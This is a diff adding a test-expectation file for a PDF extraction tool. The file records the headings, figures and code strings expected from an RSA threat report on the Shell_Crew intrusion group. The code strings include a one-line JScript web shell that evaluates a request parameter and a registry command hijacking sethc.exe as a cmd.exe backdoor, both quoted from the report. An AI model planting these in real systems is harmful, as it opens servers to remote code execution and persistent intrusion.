@@ -1,0 +1,83 @@
+# Written from rendered pages of rsa-shell-crew.pdf; see corpus/expect/README.md.
+
+[[heading]]
+text = "Emerging Threat Profile"
+level = 1
+
+[[heading]]
+text = "Intrusion Vector"
+level = 2
+
+[[heading]]
+text = "Intrusion Overview"
+level = 3
+
+[[heading]]
+text = "Entrenchment Techniques"
+level = 2
+
+[[heading]]
+text = "Malicious Files and Secondary Tools Hash List"
+level = 3
+
+[[heading]]
+text = "Detection, Mitigation, and Remediation"
+level = 2
+
+[[heading]]
+text = "1. Installation of Web shells"
+
+[[heading]]
+text = "Appendix 1 – Trojan.Derusbi Variants"
+level = 2
+
+[[order]]
+phrases = ["Report Overview", "Intrusion Vector", "Entrenchment Techniques", "Malicious Files and Secondary Tools", "Detection, Mitigation, and Remediation", "Conclusion", "Appendix 1 – Trojan.Derusbi Variants", "Appendix 2 – Trojan.Notepad Illustration"]
+
+[[code]]
+text = '<%@ Page Language="Jscript"%><%eval(Request.Item["password"],"unsafe");%>'
+
+[[code]]
+text = 'Options\sethc.exe" /v Debugger /t REG_SZ /d "C:\windows\system32\cmd.exe"'
+
+[[verbatim]]
+text = 'C:\Windows\system32\dllcache\sethc.exe'
+
+[[verbatim]]
+text = "After obtaining this password hash, Shell_Crew was able to recover the password associated with the administrative account, likely by using pre-computed rainbow tables."
+
+[[table]]
+page = 15
+header = ["MD5 Hash", "Description"]
+
+[[figure]]
+page = 6
+box = [56, 301, 567, 674]
+caption_contains = "Figure 1"
+
+[[figure]]
+page = 14
+box = [82, 396, 528, 630]
+caption_contains = "Figure 19"
+
+[[figure]]
+page = 18
+box = [124, 135, 506, 474]
+caption_contains = "Figure 21"
+
+[[figure]]
+page = 38
+box = [54, 73, 576, 451]
+caption_contains = "Figure 50"
+
+[[absent]]
+text = "RSA Emerging Threat Profile: Shell_Crew"
+
+[[absent]]
+text = "Page 27"
+
+[[not_heading]]
+text = "Figure 18: Registry modification to invoke sethc.exe debugging"
+
+[[not_heading]]
+text = "Figure 7: Example of a simple Shell_Crew Web shell"
